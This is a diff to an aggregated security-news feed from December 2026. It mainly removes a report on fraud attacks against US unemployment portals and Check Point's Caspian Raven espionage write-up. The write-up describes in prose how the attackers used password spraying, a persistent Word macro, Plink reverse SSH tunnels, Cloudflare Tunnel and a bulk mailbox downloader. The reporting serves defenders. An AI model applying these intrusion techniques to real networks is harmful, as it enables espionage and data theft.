+### [Deloitte Says US Employee Payroll Data Affected By Cybersecurity Incident](https://news.google.com/rss/articles/CBMitAFBVV95cUxQLWRSNGd5V3hJMGJsNHBoVmthallYWnhsS1J4NHVjZThvZzVmREtIb0h2cFZaRTA2VnpfbFlWaFE3bVZnbzhPRTlGSURrZVlDWjZKakpfTkhNbS1oSm9ZdmJBZnpDdEFnTUpZRTNRd2VpVUFnLTByMUtDTXN0Q0VSdXljalNETllGemQwVWVSQk5TSzdUYmZNazRDZlRnNjl4T0ROVW43VjlKc3lEZUxZdnlzUlLSAbwBQVVfeXFMTmVmZXQxSUZXTmJzYkI4amgwell6Nnota3FSd0pwTnQycU8zeVBsMUN4Z3prMU9xaUYtZzRpbVoyQjJTbDBULXN6Y0xYTGxvUGhwUVZhLWhkVVpYcWVYZUxzZVJLSzhKcmc0eUx5OU5FUGU5Q0VweTVNV1U1U25DRS1BS0cwQXVmRFYzMkhYbHV4dWdhNXluWFlFTzBJQlBmbHczN0hwNzlfYmFyNmdoZkxQZ2g2MllEQ0IxbFc?oc=5)
 2026-12-12 · Google News: Deloitte · Deloitte
 Evidence: aggregator · single source · no text
 
@@ -17137,15 +18053,7 @@ Evidence: aggregator · single source · no text
 2026-12-12 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
 
-### [Alberta’s breach shows who controls the story now](https://news.google.com/rss/articles/CBMikgFBVV95cUxQajZ1Y1owSUxESEgwSVJ3cFltallPZmJtdDRWWkM1OGI0UnNLVDZYRENXcDVxazlqV2Rndm91aTN1S3RXb2tIcEhYdFpuMnF1UTE0c3REc0c1bDdVU2hsV3dkVklRUlQ5dHhrQWdNbWJ5QkRoTmZ4bjRlVjF1RFFoS2hGMUJDeTNqSDJaSWw3QldIdw?oc=5)
-2026-12-12 · Google News: NCC Group · NCC Group
-Evidence: aggregator · aggregator only · no text
-
-### [Deloitte Confirms Data Breach Exposing US Employees](https://news.google.com/rss/articles/CBMikgFBVV95cUxNLU5TTDY3dXA2ZXJZUFdOMFdXSzJZenl2cVBLaHViM1VtMmpnZURoWlhrWWRHb3FmVkc3VF9KaS05N0FWamhkaFRuNG9sNDh3OW8xMlFsWFZzNWxhY1BaZm04UXoyVXRIZE1BczJ4THJsd1BJWkpWbDc2OTNGQ0J5OW1Ec0NaR1ZfY0d4MVhqT0Mwdw?oc=5)
-2026-12-12 · Google News: Deloitte · Deloitte
-Evidence: aggregator · single source · no text
-
-### [Deloitte Says US Employee Payroll Data Affected By Cybersecurity Incident](https://news.google.com/rss/articles/CBMitAFBVV95cUxQLWRSNGd5V3hJMGJsNHBoVmthallYWnhsS1J4NHVjZThvZzVmREtIb0h2cFZaRTA2VnpfbFlWaFE3bVZnbzhPRTlGSURrZVlDWjZKakpfTkhNbS1oSm9ZdmJBZnpDdEFnTUpZRTNRd2VpVUFnLTByMUtDTXN0Q0VSdXljalNETllGemQwVWVSQk5TSzdUYmZNazRDZlRnNjl4T0ROVW43VjlKc3lEZUxZdnlzUlLSAbwBQVVfeXFMTmVmZXQxSUZXTmJzYkI4amgwell6Nnota3FSd0pwTnQycU8zeVBsMUN4Z3prMU9xaUYtZzRpbVoyQjJTbDBULXN6Y0xYTGxvUGhwUVZhLWhkVVpYcWVYZUxzZVJLSzhKcmc0eUx5OU5FUGU5Q0VweTVNV1U1U25DRS1BS0cwQXVmRFYzMkhYbHV4dWdhNXluWFlFTzBJQlBmbHczN0hwNzlfYmFyNmdoZkxQZ2g2MllEQ0IxbFc?oc=5)
+### [Deloitte reports cybersecurity breach impacting US employee payroll information](https://news.google.com/rss/articles/CBMiqgFBVV95cUxPM0owTXJVTHZTYjB4ejdqSmxaRmNxa2pMUmxISjNOVkcxMkg5MFBxU2t6RWNaaTJaXzc5MGxsdGlDRGI3UWtXeGtSRXAzaUUwYnFLMERIWUtTTVNvMU1RUGkxMVFBOTR3UGk1azVsWUs0VnhqeVdhUkVMVjhGMnl0MHBjbk43WlJRR0pBSzdmRE9kZXMtWl92aUl3OHNvY2dQdk9DS1hUd2Q3Zw?oc=5)
 2026-12-12 · Google News: Deloitte · Deloitte
 Evidence: aggregator · single source · no text
 
@@ -19041,10 +19949,6 @@ As the work went on, we realized that how well the SOC and Data Science teams wo
 2026-12-11 · Google News: NCC Group · NCC Group
 Evidence: aggregator · aggregator only · no text
 
-### [Texas unemployment portal still down; experts discuss potential AI-assisted attacks](https://news.google.com/rss/articles/CBMitgFBVV95cUxPNzdxZW1fcmJwLW5Cdy1GVW1TSkx4ZWRlZTllbUllUWFrdmVtZENfS3Q5TU1fR3cxSkFCZlV2X2Y4NDY3TXF4ekFzYUkwUVBxSnFnR0ZYN2dhZjd2amp3NDNMQi02MW5sSWNaNG5JdnJPeElsTGFxQ2dtR05RRXBuWnZYM19VcVZ0ajFYVDdGVUZzSnVINkNiREY3T3NTT3haN2s3cks3Mm4yUzFsejM3aXhqckNhdw?oc=5)
-2026-12-11 · Google News: NCC Group · NCC Group
-Evidence: aggregator · aggregator only · no text
-
 ### [Deloitte says US employee payroll data affected by cybersecurity incident](https://news.google.com/rss/articles/CBMivAFBVV95cUxQSE82YlFQcXliNVZXMHZlSTZDZG4zdERfcWtjZ2JSbnE5WU9wU2taaENYTjdlVG9ES2tTdV95QnJxbGhnVnhXVHAtNjRBcmRvdVNFLWE0UFJpeVUxcElhQmhfT0JOUnAwTFRCZFFxLUw1eGhwZDJ6emQzVnlJOUFzSkNzb0xBLXRKNXRTTFB4UmNqMWtxaFFCcHoyMTBBbDBPY1VMWVB0RUtHVHhBRXo2UGRMZ0NDdGY2NnRaMw?oc=5)
 2026-12-11 · Google News: Deloitte · Deloitte
 Evidence: aggregator · single source · no text
@@ -19433,62 +20337,6 @@ Dear diary: how OpenAI’s Computer History feature works, and why it’s risky
 
 Attacks on Gemini: the possibilities are endless
 
-### [Cyberattacks hit unemployment systems in at least 17 US states](https://www.malwarebytes.com/blog/news/2026/12/cyberattacks-hit-unemployment-systems-in-at-least-17-us-states)
-2026-12-10 · Malwarebytes Labs
-Evidence: first-party · 3 sources · full text
-
-> The attacks began on Friday, December 4
-
-.kadence-column496540_37b17c-df > .kt-inside-inner-col{padding-top:20px;padding-right:20px;padding-bottom:10px;padding-left:20px;}.kadence-column496540_37b17c-df > .kt-inside-inner-col{column-gap:var(--global-kb-gap-sm, 1rem);}.kadence-column496540_37b17c-df > .kt-inside-inner-col{flex-direction:column;}.kadence-column496540_37b17c-df > .kt-inside-inner-col > .aligncenter{width:100%;}.kadence-column496540_37b17c-df > .kt-inside-inner-col{background-color:rgba(255, 229, 229, 0.83);}.kadence-column496540_37b17c-df > .kt-inside-inner-col:before{opacity:0.3;}.kadence-column496540_37b17c-df{position:relative;}@media all and (max-width: 1024px){.kadence-column496540_37b17c-df > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}@media all and (max-width: 767px){.kadence-column496540_37b17c-df > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}
-
-In this article
-
-At least seven states took their unemployment portals offline
-
-States flagged claims in deceased people’s names and unusual changes to claimants’ email and bank details
-
-If you receive unemployment benefits, check the email and bank details on file and watch for fake messages asking you to “verify” your account
-
-Cyberattacks hit the unemployment insurance systems of at least 17 US states in six days, according to a government official who spoke to the Associated Press.
-
-The attacks began on Friday, December 4. At least seven states pulled their portals offline in response.
-
-The official, who spoke on condition of anonymity, said states briefed the US Labor Department on the attacks at a meeting on Wednesday, December 9. They described spikes in claims filed under the names of people who had died. They also described an unusual number of changes to claimants’ email and banking details.
-
-A Washington Post source confirmed that analysis by an interstate fraud-prevention group found a spike in applications with “deceased claimant indicators.”
-
-On Wednesday evening, unemployment sites were down or restricted in Kansas, Maryland, Missouri, New Jersey, Pennsylvania, South Carolina, South Dakota, Texas, and Wisconsin. It wasn’t clear whether all nine outages were linked to the attacks.
-
-The Labor Department told USA TODAY that a criminal investigation is underway. The attack method and the attackers are unconfirmed. Most reports describe the attacks as AI-driven, but it’s still unclear how AI was used.
-
-The pattern points to fraud, not just disruption. Claims filed in the names of people who had died suggest someone may be using stolen identities to file new claims. Changes to email and bank details are a classic account-takeover step. Changing the bank details could redirect a claimant’s benefits. Changing the email address could stop the claimant from seeing alerts about the change.
-
-Several groups could face financial consequences:
-
-People receiving benefits could have their payments redirected or email addresses changed, or face delays while portals are down. Wisconsin kept processing claims, but some states directed people to phone lines while their sites were offline.
-
-People who have never claimed benefits could still have a claim filed in their name. Families may also receive notices about claims filed in the name of a relative who has died. Victims may find out only when a Form 1099-G arrives for benefits they never received.
-
-State agencies and taxpayers could face costs from fraudulent payments and the work needed to put things right.
-
-The US is the latest country to report cyberattacks on government systems. Last month, attacks also hit the Canadian government and Britain’s pensions department.
-
-How to stay safe
-
-Even if your state hasn’t reported an attack, it’s worth checking your account. The full scope is still unclear.
-
-If you think someone has filed a claim in your name, the Labor Department recommends the following steps:
-
-Report it to the state unemployment agency where the fraud occurred. The Labor Department lists the official contacts for each state.
-
-If you get a Form 1099-G for benefits you didn’t receive, ask the state for a corrected form. Report only the benefits you actually received when you file your taxes.
-
-Check your credit reports for accounts you didn’t open.
-
-Scammers often exploit news like this. Watch for emails, texts, or social media messages asking you to “verify” your account. Go directly to your state agency’s official website instead of clicking a link or replying with personal information. If you’re unsure whether a message is a scam, the free Malwarebytes Scam Guard can help you assess it and decide what to do next.
-
-Let’s face it, an incognito window can only do so much. Breaches, dark web trading, credit fraud. Malwarebytes Identity Theft Protection monitors for all of it, alerts you fast, and comes with identity theft insurance.
-
 ### [Planning for the holidays, and your next cybersecurity event](https://blog.talosintelligence.com/planning-for-the-holidays-and-your-next-cybersecurity-event/)
 2026-12-10 · Talos Intelligence · Cisco Security
 Evidence: first-party · single source · full text
@@ -19657,8 +20505,8 @@ To explore all 10 failure modes and the GSF-Risk Framework, read the full Zero T
 
 The post Zero Trust Is Not Enough for AI Security: How Agents Fail Together appeared first on Check Point Research.
 
-### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blog/threat-research~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
-2026-12-10 · Fortinet Threat Research · Fortinet
+### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blogs~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
+2026-12-10 · Fortinet Blog · Fortinet
 Evidence: first-party · 3 sources · full text
 
 > ” FortiMail also integrates with FortiSandbox to analyze suspicious attachments and help protect against known and unknown email threats, including phishing and malware
@@ -19715,8 +20563,8 @@ DLL
 
 e4840cb02b11002f67bf6bc72b731916d57376ec435c4c62f4ac5bf7ce3078f7 c592c49c046d89dcbe40d33bea666c6ea2aeba47787be6604f704c1f27b2b86b
 
-### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blogs~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
-2026-12-10 · Fortinet Blog · Fortinet
+### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blog/threat-research~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
+2026-12-10 · Fortinet Threat Research · Fortinet
 Evidence: first-party · 3 sources · full text
 
 > ” FortiMail also integrates with FortiSandbox to analyze suspicious attachments and help protect against known and unknown email threats, including phishing and malware
@@ -22406,106 +23254,6 @@ Credential Access
 Input Capture: Web Portal Capture (T1056.003)
 
 Kit logs sign-in request bodies, cookies, and token-call replies to .d/ev.jsonl
-
-### [Caspian Raven: Cyber Espionage Targets Central Asia’s Energy and Defense Sectors](https://blog.checkpoint.com/security/caspian-raven-cyber-espionage-targets-central-asias-energy-and-defense-sectors/)
-2026-12-09 · Check Point Blog · Microsoft Security
-Evidence: first-party · 2 sources · full text
-
-> CPR also assesses that compromised email accounts may have supported follow-on phishing, allowing attackers to distribute malicious documents through legitimate accounts that...
-
-Check Point Research (CPR) has uncovered a cyber espionage campaign targeting energy, defense, government and aviation organizations across Central Asia and the Caucasus. Tracked as Caspian Raven, the suspected Russian state-aligned operation targeted 36 organizations and systems between April and early November 2026, with confirmed network compromises and data theft. The investigation reveals how the attackers combined phishing, stolen credentials and legitimate remote-access tools to collect sensitive communications while concealing their operations.
-
-Key Findings
-
-Check Point Research tracked Caspian Raven from April to November 2026, identifying 36 targets across energy, defense, government and aviation sectors.
-
-CPR confirmed data exfiltration in two cases in Kazakhstan, alongside compromised systems in Uzbekistan and Armenia.
-
-The attackers primarily sought access to Microsoft Exchange mailboxes, potentially exposing sensitive energy negotiations, export plans and defense communications.
-
-Caspian Raven used malicious Word documents, password spraying and legitimate tunneling tools, including Plink and Cloudflare Tunnel, to compromise networks and maintain access.
-
-CPR links Caspian Raven to TAG-110, a suspected Russian state-aligned espionage actor, based on similarities in malware behavior and targeting.
-
-Why Is Caspian Raven Targeting Central Asia’s Energy and Defense Sectors?
-
-Central Asia occupies a strategically important position in global energy markets, particularly through its oil and uranium resources. Kazakhstan is a major crude oil exporter, with most of its exports passing through Russia, while Kazakhstan and Uzbekistan together accounted for approximately 45% of global mined uranium production in 2024. This makes organizations operating in these sectors valuable intelligence targets, especially given the region’s economic and geopolitical significance.
-
-Check Point Research assesses that Caspian Raven’s primary objective was to collect sensitive email communications from Microsoft Exchange mailboxes. Correspondence between energy producers, government ministries and international buyers could reveal confidential contract negotiations, anticipated production changes or plans to redirect oil exports through routes that bypass Russia. Similar access to government and defense communications could provide insight into regional security partnerships and diplomatic developments.
-
-CPR assesses that this intelligence gathering may support Russian intelligence interests’ efforts to maintain influence in Central Asia. While researchers confirmed data exfiltration in two cases in Kazakhstan, the specific information obtained remains unknown, meaning the potential strategic value of the stolen communications reflects the assessed objectives rather than confirmed outcomes.
-
-How Did Caspian Raven Compromise Organizations and Maintain Access?
-
-Caspian Raven combined targeted phishing with credential-based attacks to gain access to victim environments. Researchers observed password spraying against internet-facing services, including Outlook Web Access servers, alongside activity targeting Fortinet FortiGate firewalls and VPN gateways.
-
-In one investigated intrusion, the attackers delivered a malicious Microsoft Word document impersonating an Uzbek government institution. Once its embedded macro was enabled, the document installed itself as a persistent Word template, allowing malicious code to execute whenever Microsoft Word started. The macro collected information about the compromised computer and contacted attacker-controlled infrastructure to retrieve further instructions.
-
-One of the campaign’s most notable characteristics was its use of legitimate software for remote access. On a compromised workstation in Uzbekistan, researchers observed Microsoft Word launching a hidden command shell that executed Plink, a legitimate SSH utility. The tool established a reverse connection to attacker-controlled infrastructure, potentially allowing the operators to interact remotely with services on the infected machine.
-
-The attackers also deployed Cloudflare Tunnel, installing its cloudflared client as a Windows service. Although the technology is normally used to provide secure access to internal applications, it can also be abused to maintain unauthorized connectivity through outbound connections. Installing the client as a service could allow that access to persist after a system restart.
-
-Researchers additionally identified internal network scanning for SMB services, suggesting that the attackers were exploring other accessible systems within compromised environments. Together, these techniques demonstrate how legitimate administration tools can be repurposed for espionage, potentially making malicious activity harder to distinguish from authorized operations.
-
-Figure 1 – Caspian Raven Connects to Targeted VPN Gateways
-
-What Information Did Caspian Raven Steal?
-
-The investigation uncovered a post-compromise tool designed to connect to Microsoft Exchange servers using stolen authentication credentials and download mailbox contents in bulk. The Python-based downloader retrieved messages from multiple folders, including Inbox, Sent, Drafts, Trash and Junk, saving them locally for subsequent review.
-
-For organizations involved in energy production, defense or government operations, access to email correspondence can expose commercially and politically sensitive information. CPR also assesses that compromised email accounts may have supported follow-on phishing, allowing attackers to distribute malicious documents through legitimate accounts that recipients would be more likely to trust.
-
-Figure 2 – Document Masquerades as Uzbekistan’s Ministry of Justice Training Institute
-
-What Was the Confirmed Impact?
-
-Between April and early November 2026, CPR identified 36 targets associated with Caspian Raven, although confirmed compromises represented a smaller subset of the observed activity.
-
-In Kazakhstan, researchers confirmed data exfiltration in two cases. In Uzbekistan, the attackers compromised three machines within a single network, where command-and-control communications were also observed. A separate investigation in Armenia confirmed one compromised computer, although data exfiltration was not established in either Uzbekistan or Armenia.
-
-These findings demonstrate that the campaign progressed beyond reconnaissance and attempted intrusion, resulting in confirmed network compromises and data theft. CPR observed no further activity after early November 2026, although this does not establish that the actor has permanently ceased operations.
-
-Who Is Behind Caspian Raven, and What Is Its Connection to Russia?
-
-Check Point Research assesses that Caspian Raven is likely a state-aligned espionage actor and associates the activity with TAG-110, a threat actor previously documented by Recorded Future.
-
-The connection is supported by similarities in malware behavior and targeting. The malicious Word document examined by CPR used persistence and command-retrieval techniques resembling previously reported TAG-110 samples, while the campaign’s focus on Kazakhstan and Uzbekistan also aligns with the group’s documented activity.
-
-TAG-110 overlaps with activity tracked by Ukraine’s national cyber incident response team, CERT-UA, as UAC-0063. CERT-UA has linked UAC-0063 to APT28, also known as Fancy Bear, with medium confidence. APT28 is a Russian espionage group associated by U.S. and UK authorities with Unit 26165 of Russia’s military intelligence service, the GRU.
-
-Additional evidence included Russian-speaking hosting infrastructure and operational activity consistent with weekday working hours in the UTC+3 time zone. Combined with the campaign’s strategic targeting, these findings support CPR’s assessment of likely state-aligned espionage, although they do not independently establish direct involvement by APT28 or the GRU.
-
-How Did Caspian Raven Conceal Its Operations Using Starlink?
-
-Caspian Raven demonstrated considerable attention to operational security, routing connections through as many as three virtual private servers before reaching targeted networks. These intermediary systems obscured the original source of the traffic and complicated efforts to trace activity back to the operators.
-
-Researchers also identified connections originating from Starlink IP addresses geolocated to Bulgaria. However, Starlink users in neighboring countries can also appear under Bulgarian IP addresses, meaning the observations do not establish the attackers’ physical location.
-
-While the multiple server hops indicate a deliberate effort to conceal the origin of connections, CPR could not confirm whether Starlink was specifically selected for that purpose. The findings nevertheless illustrate how attackers can combine legitimate connectivity services and layered infrastructure to complicate cyber espionage investigations.
-
-Did Caspian Raven Target Organizations Beyond Central Asia?
-
-Although Kazakhstan and Uzbekistan were the campaign’s primary focus, CPR identified targeting across Armenia, Georgia, Azerbaijan and Türkiye, alongside reconnaissance extending into South Asia.
-
-In Pakistan, the actor probed a VPN belonging to a power market operator. In Bangladesh, it attempted to identify valid Microsoft 365 accounts associated with a defense organization, while in Bhutan it probed a VPN used by government services. Successful access was not confirmed in these cases, but the activity aligns with the campaign’s broader interest in energy, defense and government organizations.
-
-The investigation also uncovered potentially related activity in Ukraine. In August 2026, researchers observed a server probing an IP camera in Kyiv for an authentication bypass vulnerability. The same server was subsequently linked to Caspian Raven in October, raising the possibility that the actor conducted the earlier reconnaissance. However, researchers did not confirm that the camera was compromised or that its footage was accessed.
-
-Figure 3 – Caspian Raven’s Victimology
-
-How Can Organizations Stay Protected?
-
-Caspian Raven highlights the intelligence value of organizations operating at the intersection of energy, defense and government, particularly in regions where resource supply and geopolitical interests are closely connected. The campaign’s confirmed compromises and data exfiltration demonstrate how attackers can gain access to sensitive communications while using legitimate technologies to maintain their presence and conceal their operations.
-
-For organizations, the findings reinforce the importance of protecting both endpoints and email environments, particularly against threats that exploit trusted applications and compromised credentials. Check Point provides security capabilities that address several of the techniques observed in this campaign:
-
-Check Point Endpoint Security: Provides behavioral threat prevention, detection and response capabilities to identify suspicious activity on compromised devices. During this investigation, Check Point’s Endpoint Behavioral Guard detected Microsoft Word launching a suspicious command shell, helping researchers uncover the intrusion.
-
-Check Point Email Security: Helps protect organizations against phishing, malicious attachments and account compromise, addressing key techniques used by Caspian Raven to gain initial access and potentially conduct follow-on attacks.
-
-Beyond these protections, organizations should strengthen authentication for internet-facing services, monitor unusual mailbox activity and investigate unauthorized remote-access tools or outbound connections. Combining these measures with endpoint and email security can help organizations detect suspicious behavior across different stages of an intrusion and reduce the risk of sensitive information being exposed.
-
-For the full technical analysis, read the research from Check Point Research here.
 
 ### [The Malware Iran Used to Hack US Water Utilities Was Disruptive, Simple, and Likely AI-Coded](https://www.wired.com/story/the-malware-iran-used-to-hack-us-water-utilities-was-disruptive-simple-and-likely-ai-coded/)
 2026-12-09 · Wired Security
@@ -28473,12 +29221,12 @@ TFG later revealed that customer data was breached in the incident.
 
 Image credit: mailcaroline / Shutterstock.com
 
-### [Accenture Investigates Ransomware Claims Amid Client Data Concerns](https://news.google.com/rss/articles/CBMilAFBVV95cUxQYlZCUVhVdVQzSS1XWUdjam9JUklNSGI2aF94WGloYWF3YmhDMElqaVZrX0ZiaUFEVDlLZ0g3dDJGTTdSVUxvdWpuRFB5ZXdQRkZDVXRzQWdBZHR0QmRCUzZ1X1hONUljWVhPVVdSYjBGMlVlakNwWFppZHU3Wl9JallPdkx2LXVvSzR2ZXJZTlVOdHpN?oc=5)
-2026-12-04 · Google News: Accenture · Accenture
-Evidence: aggregator · aggregator only · no text
-
 ### [Cloud sovereignty without compromise: a playbook for trusted innovation](https://news.google.com/rss/articles/CBMipgFBVV95cUxPcm9GQlB1M01yc2lwSkxDWktMby1TNVo3amVkYnNsazk0NUY1RWJRZlROc1Ntb0RWZ3lJNk1NWFBwWjZISnpqRmlrZG0tZGhNc3FIWU05WTRoM2M1aVMyS0d5T0lySXlPSzBJSTRzVlE5YV9LNFVrck9PXzdHU3dPOURyaHFqX1JGSUhnSDFsLXFpRmFHdXRLbTJoMS1JMDkxd2hoNl93?oc=5)
 2026-12-04 · Google News: PwC · PwC
+Evidence: aggregator · aggregator only · no text
+
+### [Accenture Probes Ransomware Claims and Client Data Risks](https://news.google.com/rss/articles/CBMilAFBVV95cUxQYlZCUVhVdVQzSS1XWUdjam9JUklNSGI2aF94WGloYWF3YmhDMElqaVZrX0ZiaUFEVDlLZ0g3dDJGTTdSVUxvdWpuRFB5ZXdQRkZDVXRzQWdBZHR0QmRCUzZ1X1hONUljWVhPVVdSYjBGMlVlakNwWFppZHU3Wl9JallPdkx2LXVvSzR2ZXJZTlVOdHpN?oc=5)
+2026-12-04 · Google News: Accenture · Accenture
 Evidence: aggregator · aggregator only · no text
 
 ### [Phishing Defense During Critical Service Outages](https://cofense.com/blog/phishing-defense-during-critical-service-outages)
@@ -30597,10 +31345,6 @@ Social media companies earned nearly £3.8bn ($5.2bn) in revenue from malicious 
 
 “Scam adverts will stay on these services until they cost more than they earn,” argued Frost “Whether through fines or contributions to reimbursement, the cost of the harm must fall on the providers that profit from it.”
 
-### [Hackers have a new AI tool called ARTEX that turns one person into an army of hackers. It's causing global chaos.](https://news.google.com/rss/articles/CBMiugFBVV95cUxPc1lfMV9XaXFrWFd6elFDRnU1NGVNd2N4WngwMWRxWmlobFpQeXdTRjV5bjhfU1QwV1VlbWwtWWUxVjlISDlJd29TdzRJUUxTd3Zpd3k4bXNzUmRsa1NPN0Ixb0NGMnozYWdNOG5CcUU1VEZLX3VVRjRqZlNqc1duYUFFOUtXUlBfS002anEzWUluNkx2amotMjVvek0yVVUyUUFYR09IMEdxZm0tTnpjVkdETG5LZ0tfd2c?oc=5)
-2026-12-03 · Google News: Optiv · Optiv
-Evidence: aggregator · aggregator only · no text
-
 ### [Accenture and Foxconn hit by INC and WhiteArmor Ransomware Gangs in separate Cyberattacks](https://news.google.com/rss/articles/CBMiyAFBVV95cUxOdnJBVG5PbllJTVpOWEpGX3NtcEllelQyQkpPeUpQT0hqZFV0dlhFOC1pS2lYOEgwell0YlhZY0ZyNmVjQlRoUUY2RGpybnMwMndTSmpEbHZuTFphd3paRGNlTlo4V1p2dU5BNTQxdkczVHpKcWFuaHVfOWpOcVp1NzNmdUFaWERLalBPZ1JOa0JOejJNb1poWV9wRjcwdGJxc0tNMXdoVExnbTRWTVRaR2l3cGZnOVY0ZDljWmpRM1lGM3hKdExvVQ?oc=5)
 2026-12-03 · Google News: Accenture · Accenture
 Evidence: aggregator · aggregator only · no text
@@ -32461,10 +33205,6 @@ My next post takes this a step further and covers a separate workflow that autom
 
 ### [Deloitte Accuses Contractor of Stealing AI Trade Secrets](https://news.google.com/rss/articles/CBMiiAFBVV95cUxOMTBVUzNHZjh6WmREUFBDNHFRSWtOUzhiQ3BuT0h5eXBBM3p1MXdlOXV3cFNWaVZTY0pHTUVSZThKVmprR0hRdVd5cVdmakhULXZJT3RPb1IyY3lMdnFNRTVWaXRFVjVLTS1CVDRlZlhlby1rQUJrMUV4OS00MHZDUXRmakZGSkda?oc=5)
 2026-12-02 · Google News: Deloitte · Deloitte
-Evidence: aggregator · aggregator only · no text
-
-### [Accenture, Foxconn confirm breaches after ransomware groups claim attacks](https://news.google.com/rss/articles/CBMiakFVX3lxTFBRbGJIb0MxNGx6VUtUUGFlR1QyY0VIdlE0ejY1NWFWd3lZU2pNa2lzVXJuUFVKRDV0QWtJV2cwVUp6M1hCc1M0VVBNajRpMDBYbm41NVk4ajMtYWNETmlFX0luZ3U4LUFtX2c?oc=5)
-2026-12-02 · Google News: Accenture · Accenture
 Evidence: aggregator · aggregator only · no text
 
 ### [Fake Adobe Update Emails Are Handing Threat Actors Remote Control of Victims’ Computers](https://cofense.com/blog/fake-adobe-update-emails-are-handing-threat-actors-remote-control-of-victims-computers)
@@ -38542,10 +39282,6 @@ Who controls the tools our agents connect to? Who is the publisher and where doe
 Can we verify the code those tools run? Does it match the publisher’s claims?
 
 Will we know when that code changes? Can you see changes to a tool that runs on someone else’s infrastructure?
-
-### [Rapid7: How NEXT Data Breach Exposes Retail Supplier Risk](https://news.google.com/rss/articles/CBMiiwFBVV95cUxPRmUzSmRwemFaZnpnRXJ6dUdid0w1dkdTUFJNWHVwNTktVlVFTjNtZ19rOW05cU84emF0bmJnTTd1cW4zQVJaZm1RbDRIbnNsYWFtQWF4bWFJdXZyTzkzX1dBRVgyN1VtemhqUmFaM3FFdWd4TWFQdEl6OElmRGJvckNlYTZNUVQ1NWZr?oc=5)
-2026-11-24 · Google News: SonicWall · Rapid7
-Evidence: aggregator · aggregator only · no text
 
 ### [Report: Deloitte finds manufacturing expanded in 2026 despite supply chain uncertainties](https://news.google.com/rss/articles/CBMi3gFBVV95cUxNWmI0b3QxYjZlMGtXRWRQTGdHR1lLT29FNkE5UHNzRVVWbTMydVhyaDdjSXdXMllLaTI4VG1rRGJqWVpjNm9kalhHdVpzWlVpbHcxTUNlZFY2NnF0aXRnc0pWQ2NWOWFaY2lpNVhvTmxPNWlocEJsVHJZamxWV2N4RGpwS3NoaWJJUjBfTTFuTUFKaEpyaFgwbXQ3eDlBT3pFb0hfel90aVBMOGhOLXgxM1hsdzZOd2Y0bUxGNFN2WmpBREZLbHFZbW5FOWdDalZZcTV5ejdQT2VSbDVZenc?oc=5)
 2026-11-24 · Google News: Deloitte · Secureworks
